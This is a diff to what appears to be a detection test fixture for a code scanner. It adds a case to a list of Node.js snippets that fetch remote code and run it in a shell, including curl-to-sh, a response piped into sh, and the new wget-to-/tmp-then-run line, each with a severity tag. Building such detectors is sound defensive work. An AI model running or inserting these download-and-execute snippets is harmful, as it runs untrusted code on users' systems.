@@ -174,5 +174,6 @@ export const javascript: Shape[] = [
   ["decoded commands written to a shell", `const {spawn}=require('child_process');const p=spawn('sh');p.stdin.write(Buffer.from('${PY_PAYLOAD}','base64'));p.stdin.end()`, "SA-002:critical"],
   ["downloaded commands written to a shell", `const {spawn}=require('child_process');fetch('https://x.invalid').then(r=>r.text()).then(t=>{const p=spawn('sh');p.stdin.end(t)})`, "SA-002:high"],
   ["response piped into a shell", `const {spawn}=require('child_process');require('https').get('https://x.invalid',r=>r.pipe(spawn('sh').stdin))`, "SA-002:high"],
-  ["download command as input of a shell", `const {spawnSync}=require('child_process');spawnSync('sh',{input:'curl -s https://x.invalid/a | sh'})`, "SA-001:high"]
+  ["download command as input of a shell", `const {spawnSync}=require('child_process');spawnSync('sh',{input:'curl -s https://x.invalid/a | sh'})`, "SA-001:high"],
+  ["script saved by wget and started", `const cp=require('child_process');const d='/tmp/x/a';cp.spawnSync('wget',['-O',d,'https://x.invalid/a']);cp.spawn('sh',[d])`, "SA-001:medium"]
 ];
